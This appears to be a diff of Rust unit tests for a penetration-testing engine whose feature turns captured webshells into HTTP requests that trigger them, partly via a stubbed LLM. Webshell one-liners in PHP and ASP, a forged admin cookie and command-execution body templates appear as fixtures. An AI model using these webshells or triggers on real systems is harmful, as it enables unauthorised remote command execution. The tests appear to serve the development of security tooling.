+    assert_eq!(cand["title"], "upload direct write");
+    assert_eq!(cand["method"], "POST");
+    assert_eq!(
+        cand["url"], "http://10.1.1.5",
+        "候选 url 含「待补」→ 操作员基址替换"
+    );
+    assert_eq!(cand["capture_name"], "shell.php");
+    assert!(
+        cand["reason"]
+            .as_str()
+            .unwrap()
+            .contains("（模型 leverage-fake）"),
+        "模型署名进 reason: {}",
+        cand["reason"]
+    );
+    assert_eq!(cand["headers"]["Cookie"], "admin=1");
+    let notes: Vec<String> = v["notes"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .map(|n| n.as_str().unwrap().to_string())
+        .collect();
+    assert!(
+        notes.iter().any(|n| n.contains("LLM 候选生成")),
+        "{notes:?}"
+    );
+
+    // 缴获缺席 / 空白内容拒。
+    let e = engine.capture_leverage("cap-ghost", None).unwrap_err();
+    assert!(e.contains("缴获不存在"), "{e}");
+    let empty_cap = engine
+        .capture_add(
+            Some(&t.target_id),
+            "file",
+            "blank.txt",
+            &b64s(b"   \n"),
+            None,
+            None,
+        )
+        .unwrap();
+    let e = engine
+        .capture_leverage(empty_cap["capture_id"].as_str().unwrap(), None)
+        .unwrap_err();
+    assert!(e.contains("空白"), "{e}");
+
+    // 急停罩。
+    let estop = std::sync::Arc::new(std::sync::atomic::AtomicBool::new(true));
+    let engine_frozen = engine_at(&env, Some(fake_llm_leverage), estop);
+    let e = engine_frozen
+        .capture_leverage(cap["capture_id"].as_str().unwrap(), None)
+        .unwrap_err();
+    assert!(e.contains("急停"), "{e}");
+
+    // 未接线 → 机械兜底（参数抠取 gc_cmd → POST 体候选）。
+    let env2 = make_env(None);
+    let engine2 = engine_at(&env2, None, no_estop());
+    let cap2 = engine2
+        .capture_add(
+            None,
+            "response",
+            "resp.php",
+            &b64s(shell_src.as_bytes()),
+            None,
+            None,
+        )
+        .unwrap();
+    let v2 = engine2
+        .capture_leverage(cap2["capture_id"].as_str().unwrap(), None)
+        .unwrap();
+    assert_eq!(v2["source"], "mechanical");
+    assert_eq!(v2["candidate"]["method"], "POST");
+    assert_eq!(v2["candidate"]["body_template"], "gc_cmd=<命令>");
+    assert!(
+        v2["candidate"]["reason"]
+            .as_str()
+            .unwrap()
+            .contains("gc_cmd"),
+        "机械候选点明参数依据"
+    );
+    assert!(v2["candidate"]["url"] == "<入口地址待补>", "无基址占位");
+    let notes2: Vec<String> = v2["notes"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .map(|n| n.as_str().unwrap().to_string())
+        .collect();
+    assert!(notes2.iter().any(|n| n.contains("未接线")), "{notes2:?}");
+
+    // 输出不可解析 → 机械兜底 + 注记。
+    let env3 = make_env(None);
+    let engine3 = engine_at(&env3, Some(fake_llm_garbage), no_estop());
+    let cap3 = engine3
+        .capture_add(
+            None,
+            "terminal",
+            "sess.log",
+            &b64s(b"whoami\nroot"),
+            None,
+            None,
+        )
+        .unwrap();
+    let v3 = engine3
+        .capture_leverage(cap3["capture_id"].as_str().unwrap(), None)
+        .unwrap();
+    assert_eq!(v3["source"], "mechanical");
+    let notes3: Vec<String> = v3["notes"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .map(|n| n.as_str().unwrap().to_string())
+        .collect();
+    assert!(notes3.iter().any(|n| n.contains("不可解析")), "{notes3:?}");
+    // 无触发参数内容 → GET 通用占位候选。
+    assert_eq!(v3["candidate"]["method"], "GET");
+    assert!(
+        v3["candidate"]["reason"]
+            .as_str()
+            .unwrap()
+            .contains("未识别到触发参数"),
+        "{}",
+        v3["candidate"]["reason"]
+    );
+}
+
+/// 机械兜底与候选解析单元（纯函数面）：三种触发参数形态抠取 / 无参数
+/// 通用占位 / 解析宽容提取（围栏文本包 JSON）/ 缺字段拒 / 非法方法拒。
+#[test]
+fn leverage_mechanical_and_parse_units() {
+    let cases = [
+        ("<?php eval($_REQUEST['up']); ?>", "up"),
+        ("<?php eval($_POST[\"do_it\"]); ?>", "do_it"),
+        ("<% Execute(Request(\"c\")) %>", "c"),
+        ("<?php echo Request['x']; ?>", "x"),
+    ];
+    for (src, want) in cases {
+        let (cand, src_tag) = crate::engine::leverage_mechanical("n", src, None);
+        assert_eq!(src_tag, crate::model::leverage_source::MECHANICAL);
+        assert_eq!(cand["body_template"], format!("{want}=<命令>"), "{src}");
+    }
+    // 通用占位（无参数形态）。
+    let (cand, _) = crate::engine::leverage_mechanical("n", "plain text", None);
+    assert_eq!(cand["method"], "GET");
+    assert_eq!(cand["body_template"], "");
+    assert_eq!(cand["url"], "<入口地址待补>");
+
+    // 解析：围栏文本包 JSON 宽容提取 + 方法归一 + 空 url 基址替换。
+    let raw = "前置说明\n```json\n{\"title\":\"t\",\"method\":\"post\",\"url\":\"\",\"body_template\":\"a=1\",\"trigger_template\":\"curl\",\"reason\":\"r\"}\n```\n后缀";
+    let v = crate::engine::leverage_parse(raw, "n", Some("http://x")).unwrap();
+    assert_eq!(v["method"], "POST", "方法归一大写");
+    assert_eq!(v["url"], "http://x", "空 url → 操作员基址");
+    // 缺必填字段 → None（机械兜底接手）。
+    assert!(crate::engine::leverage_parse("{\"title\":\"t\"}", "n", None).is_none());
+    // 非法方法 → None。
+    assert!(
+        crate::engine::leverage_parse(
+            "{\"title\":\"t\",\"method\":\"TRACE!\",\"url\":\"u\",\"body_template\":\"\",\"trigger_template\":\"c\",\"reason\":\"r\"}",
+            "n",
+            None,
+        )
+        .is_none()
+    );
+    // 纯垃圾文本 → None。
+    assert!(crate::engine::leverage_parse("no json at all", "n", None).is_none());
 }
